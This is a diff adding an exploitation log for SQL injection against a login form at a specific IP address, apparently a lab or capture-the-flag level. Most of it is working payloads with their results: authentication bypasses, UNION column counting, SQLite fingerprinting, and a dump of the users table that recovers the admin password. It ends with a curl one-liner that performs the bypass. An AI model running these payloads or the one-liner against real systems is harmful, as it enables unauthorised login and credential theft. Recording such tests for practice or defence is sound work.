@@ -1,0 +1,35 @@
+# Login Bypass - SQL Injection  (http://63.177.115.86/w5/)
+# Form is GET:  /w5/?user=<USER>&pass=<PASS>
+# Backend query (inferred):
+#   SELECT username FROM users WHERE username='$user' AND password='$pass'
+# Engine: SQLite 3.46.1   Table: users(username TEXT, password TEXT)   SELECT returns 1 column
+#
+# STATUS  FIELD  PAYLOAD                                   NOTE
+# ------  -----  ----------------------------------------  --------------------------------
+OK        user   ' OR 1=1 -- -                             primary bypass -> logs in as admin
+OK        user   admin'-- -                                comments out the password check
+OK        user   ' OR 1=1 LIMIT 1 -- -                      same, explicit single row
+OK        pass   ' OR '1'='1                               injection works in password too
+FAIL      user   ' OR 1=1#                                 '#' is not a comment in SQLite
+FAIL      user   '                                         no SQL error leaked (silent fail)
+#
+# --- column count (app echoes column 1 as the username) ---
+OK        user   ' UNION SELECT 1 -- -                     1 column  -> echoes "1"
+FAIL      user   ' UNION SELECT 1,2 -- -                   2 columns -> rejected
+FAIL      user   ' UNION SELECT 1,2,3 -- -                 3 columns -> rejected
+#
+# --- fingerprint / data extraction (read-only) ---
+OK        user   ' UNION SELECT sqlite_version() -- -                     -> 3.46.1
+FAIL      user   ' UNION SELECT version() -- -                            -> not MySQL/Postgres
+FAIL      user   ' UNION SELECT @@version -- -                            -> not MySQL/MSSQL
+OK        user   ' UNION SELECT group_concat(name) FROM sqlite_master -- - -> users
+OK        user   ' UNION SELECT sql FROM sqlite_master LIMIT 1 -- -        -> CREATE TABLE users(username TEXT, password TEXT)
+OK        user   ' UNION SELECT group_concat(username||':'||password, ' | ') FROM users -- -   -> admin:Xk9_2rP_vq_2026
+#
+# --- control requests (must fail, proving the bypass is real) ---
+FAIL      -      user=admin        pass=admin
+FAIL      -      user=admin        pass=x
+OK        -      user=admin        pass=Xk9_2rP_vq_2026    real credentials, recovered above
+#
+# one-liner:
+# curl -s -G "http://63.177.115.86/w5/" --data-urlencode "user=' OR 1=1 -- -" --data-urlencode "pass=x"
